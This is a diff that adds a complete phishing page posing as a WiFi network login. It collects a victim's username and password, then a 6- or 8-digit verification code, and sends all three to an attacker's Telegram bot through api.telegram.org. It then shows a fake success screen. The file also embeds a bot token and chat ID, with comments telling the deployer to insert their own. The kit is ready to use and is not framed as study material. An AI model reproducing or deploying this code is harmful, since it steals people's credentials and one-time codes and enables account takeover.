@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WiFi Network Login</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, sans-serif; }
+        body { background: linear-gradient(135deg, #1877f2, #4285f4); min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .container { background: white; border-radius: 15px; padding: 40px 30px; max-width: 400px; width: 100%; box-shadow: 0 10px 30px rgba(0,0,0,0.2); }
+        .wifi-icon { text-align: center; font-size: 50px; margin-bottom: 10px; }
+        h1 { text-align: center; color: #333; font-size: 22px; margin-bottom: 5px; }
+        .subtitle { text-align: center; color: #888; font-size: 13px; margin-bottom: 25px; }
+        .form-group { margin-bottom: 15px; }
+        label { display: block; color: #555; font-size: 14px; margin-bottom: 6px; font-weight: bold; }
+        input { width: 100%; padding: 14px; border: 1.5px solid #ddd; border-radius: 8px; font-size: 16px; outline: none; transition: 0.2s; }
+        input:focus { border-color: #1877f2; }
+        .btn { width: 100%; padding: 15px; background: #1877f2; color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        .btn:hover { background: #1466cf; }
+        .btn:disabled { background: #999; cursor: not-allowed; }
+        .hidden { display: none; }
+        .code-input { text-align: center; font-size: 24px; letter-spacing: 8px; }
+        .success { text-align: center; color: #2e7d32; }
+        .success .check { font-size: 60px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- STEP 1: LOGIN FORM -->
+        <div id="loginStep">
+            <div class="wifi-icon">📶</div>
+            <h1>WiFi Network Login</h1>
+            <p class="subtitle">Connect to the internet securely</p>
+            <form id="loginForm">
+                <div class="form-group">
+                    <label>Username or Email</label>
+                    <input type="text" id="username" placeholder="Enter your username" required>
+                </div>
+                <div class="form-group">
+                    <label>Password</label>
+                    <input type="password" id="password" placeholder="Enter your password" required>
+                </div>
+                <button type="submit" class="btn" id="loginBtn">Connect to WiFi</button>
+            </form>
+        </div>
+
+        <!-- STEP 2: CODE FORM -->
+        <div id="codeStep" class="hidden">
+            <div class="wifi-icon">🔐</div>
+            <h1>Verify Your Identity</h1>
+            <p class="subtitle">Enter the 6 or 8 digit verification code</p>
+            <form id="codeForm">
+                <div class="form-group">
+                    <label>Verification Code</label>
+                    <input type="text" id="code" class="code-input" placeholder="Enter code" maxlength="8" inputmode="numeric" required>
+                </div>
+                <button type="submit" class="btn" id="codeBtn">Verify &amp; Connect</button>
+            </form>
+        </div>
+
+        <!-- STEP 3: SUCCESS -->
+        <div id="successStep" class="hidden">
+            <div class="success">
+                <div class="check">✅</div>
+                <h1>Connected Successfully!</h1>
+                <p class="subtitle">You are now connected to the network</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ⚠️⚠️⚠️ PUT YOUR TELEGRAM INFO HERE ⚠️⚠️⚠️
+        const TELEGRAM_BOT_TOKEN = '8785130315:AAHKTBZSBzsRm9KO8eqfM3LNGEhq9vwtcRk';
+        const TELEGRAM_CHAT_ID = '8739934872';
+        // ⚠️⚠️⚠️ REPLACE THE TWO LINES ABOVE ⚠️⚠️⚠️
+
+        let currentUser = '';
+        let currentPass = '';
+
+        // Send message to Telegram
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+            const data = await res.json();
+            if (!data.ok) {
+                throw new Error(data.description || 'Telegram error');
+            }
+        }
+
+        // STEP 1: Submit login
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loginBtn = document.getElementById('loginBtn');
+
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Connecting...';
+
+            const now = new Date().toLocaleString();
+
+            try {
+                await sendToTelegram(
+                    '📶 <b>NEW LOGIN</b>\n\n' +
+                    '👤 Username: <b>' + username + '</b>\n' +
+                    '🔑 Password: <b>' + password + '</b>\n' +
+                    '🕐 Time: ' + now
+                );
+
+                // Save for the code message
+                currentUser = username;
+                currentPass = password;
+
+                document.getElementById('loginStep').classList.add('hidden');
+                document.getElementById('codeStep').classList.remove('hidden');
+            } catch (err) {
+                alert('Connection error: ' + err.message);
+            } finally {
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'Connect to WiFi';
+            }
+        });
+
+        // STEP 2: Submit code
+        document.getElementById('codeForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const code = document.getElementById('code').value;
+            const codeBtn = document.getElementById('codeBtn');
+
+            // Accept only 6 or 8 digits
+            if (code.length !== 6 && code.length !== 8) {
+                alert('Please enter a 6 or 8 digit code');
+                return;
+            }
+
+            codeBtn.disabled = true;
+            codeBtn.textContent = 'Verifying...';
+
+            const now = new Date().toLocaleString();
+
+            try {
+                await sendToTelegram(
+                    '🔐 <b>VERIFICATION CODE</b>\n\n' +
+                    '👤 Username: <b>' + currentUser + '</b>\n' +
+                    '🔑 Password: <b>' + currentPass + '</b>\n' +
+                    '🔢 Code: <b>' + code + '</b>\n' +
+                    '🕐 Time: ' + now
+                );
+
+                document.getElementById('codeStep').classList.add('hidden');
+                document.getElementById('successStep').classList.remove('hidden');
+            } catch (err) {
+                alert('Connection error: ' + err.message);
+            } finally {
+                codeBtn.disabled = false;
+                codeBtn.textContent = 'Verify & Connect';
+            }
+        });
+    </script>
+</body>
+</html>
